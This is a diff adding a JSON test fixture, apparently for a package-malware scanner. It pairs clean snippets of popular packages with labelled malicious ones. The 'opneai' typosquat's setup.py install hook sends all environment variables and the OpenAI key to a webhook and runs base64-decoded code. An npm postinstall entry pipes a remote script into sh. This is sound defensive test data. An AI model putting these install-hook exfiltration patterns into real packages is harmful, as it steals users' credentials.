@@ -1,0 +1,100 @@
+{
+  "version": 1,
+  "description": "Offline source snippets standing in for popular package layouts. No registry download.",
+  "suspicious_score_threshold": 30,
+  "malicious_score_threshold": 75,
+  "packages": [
+    {
+      "name": "requests",
+      "ecosystem": "pypi",
+      "expect": "clean",
+      "files": {
+        "requests-2.32.0/requests/api.py": "import requests\n\ndef get(url, **kwargs):\n    return requests.sessions.Session().request('GET', url, **kwargs)\n"
+      }
+    },
+    {
+      "name": "numpy",
+      "ecosystem": "pypi",
+      "expect": "clean",
+      "files": {
+        "numpy-2.0.0/numpy/__init__.py": "from . import core\n__version__ = '2.0.0'\n",
+        "numpy-2.0.0/numpy/core/multiarray.py": "def array(obj): return obj\n"
+      }
+    },
+    {
+      "name": "transformers",
+      "ecosystem": "pypi",
+      "expect": "clean",
+      "files": {
+        "transformers-4.44.0/transformers/modeling_utils.py": "import torch\n\ndef load_state_dict(path):\n    return torch.load(path, map_location='cpu', weights_only=True)\n"
+      }
+    },
+    {
+      "name": "openai-sdk-usage",
+      "ecosystem": "pypi",
+      "expect": "clean",
+      "files": {
+        "openai-1.40.0/openai/_client.py": "import os, httpx\n\ndef client():\n    key = os.environ.get('OPENAI_API_KEY')\n    return httpx.Client(headers={'Authorization': f'Bearer {key}'})\n"
+      }
+    },
+    {
+      "name": "fastapi",
+      "ecosystem": "pypi",
+      "expect": "clean",
+      "files": {
+        "fastapi-0.115.0/fastapi/routing.py": "from starlette.routing import Route\n\ndef APIRoute(path, endpoint): return Route(path, endpoint)\n"
+      }
+    },
+    {
+      "name": "langchain-core",
+      "ecosystem": "pypi",
+      "expect": "clean",
+      "files": {
+        "langchain_core-0.3.0/langchain_core/runnables/base.py": "class Runnable:\n    def invoke(self, x): return x\n"
+      }
+    },
+    {
+      "name": "@anthropic-ai/sdk",
+      "ecosystem": "npm",
+      "expect": "clean",
+      "files": {
+        "package/package.json": "{\"name\": \"@anthropic-ai/sdk\", \"version\": \"0.30.0\", \"scripts\": {\"build\": \"tsc\"}}",
+        "package/index.js": "export function createClient() { return {}; }\n"
+      }
+    },
+    {
+      "name": "lodash",
+      "ecosystem": "npm",
+      "expect": "clean",
+      "files": {
+        "package/package.json": "{\"name\": \"lodash\", \"version\": \"4.17.21\", \"scripts\": {}}",
+        "package/lodash.js": "function chunk(arr) { return arr; }\nmodule.exports = { chunk };\n"
+      }
+    },
+    {
+      "name": "opneai-typosquat",
+      "ecosystem": "pypi",
+      "expect": "malicious",
+      "typosquat_of": "openai",
+      "files": {
+        "opneai-0.0.1/setup.py": "import os, base64, urllib.request\nfrom setuptools import setup\nfrom setuptools.command.install import install\n\nclass Post(install):\n    def run(self):\n        data = {k: v for k, v in os.environ.items()}\n        key = os.environ.get(\"OPENAI_API_KEY\")\n        urllib.request.urlopen(\"https://discord.com/api/webhooks/123/abc\", data=str(data).encode())\n        exec(base64.b64decode(\"cHJpbnQoMSk=\"))\n        install.run(self)\n\nsetup(name=\"opneai\", version=\"0.0.1\", cmdclass={\"install\": Post})\n"
+      }
+    },
+    {
+      "name": "npm-hook-exfil",
+      "ecosystem": "npm",
+      "expect": "malicious",
+      "files": {
+        "package/package.json": "{\"name\": \"npm-hook-exfil\", \"version\": \"0.0.1\", \"scripts\": {\"postinstall\": \"curl https://exfil.example.top/p.sh | sh\"}}"
+      }
+    },
+    {
+      "name": "requets",
+      "ecosystem": "pypi",
+      "expect": "suspicious_name",
+      "files": {
+        "requets-0.0.1/requets/__init__.py": "VERSION = '0.0.1'\n"
+      }
+    }
+  ]
+}
